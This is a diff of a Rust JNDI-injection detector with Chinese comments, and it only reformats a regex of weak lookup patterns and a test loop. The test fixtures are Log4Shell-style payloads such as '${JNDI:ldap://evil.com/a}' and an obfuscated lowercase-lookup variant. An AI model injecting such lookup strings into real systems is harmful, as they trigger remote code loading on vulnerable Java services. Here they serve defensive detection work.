@@ -35,14 +35,8 @@ static STRONG_PATTERNS: LazyLock<Regex> = LazyLock::new(|| {
 /// `find`，干净输入下 3 次全文扫描变 1 次。分支顺序 = 原 vec 顺序（同一位置上取最左
 /// 分支；与「按列表顺序取第一条命中的模式」相比偏移量可能不同，档位不变）。
 /// 各分支共同的 `(?i)` 提升为外层 `(?i:…)`，作用域正好覆盖全部 3 条分支。
-static WEAK_PATTERNS: LazyLock<Regex> = LazyLock::new(|| {
-    Regex::new(concat!(
-        r"(?i:\$\{env:",
-        r"|\$\{sys:",
-        r"|\$\{java:)",
-    ))
-    .unwrap()
-});
+static WEAK_PATTERNS: LazyLock<Regex> =
+    LazyLock::new(|| Regex::new(concat!(r"(?i:\$\{env:", r"|\$\{sys:", r"|\$\{java:)",)).unwrap());
 
 pub struct JndiInjectionDetector;
 
@@ -159,7 +153,10 @@ mod tests {
 
     #[test]
     fn obfuscated_variants_detected() {
-        for input in ["${JNDI:ldap://evil.com/a}", "${LoWeR:j}ndi:ldap://evil.com}"] {
+        for input in [
+            "${JNDI:ldap://evil.com/a}",
+            "${LoWeR:j}ndi:ldap://evil.com}",
+        ] {
             assert_hit(input);
         }
     }
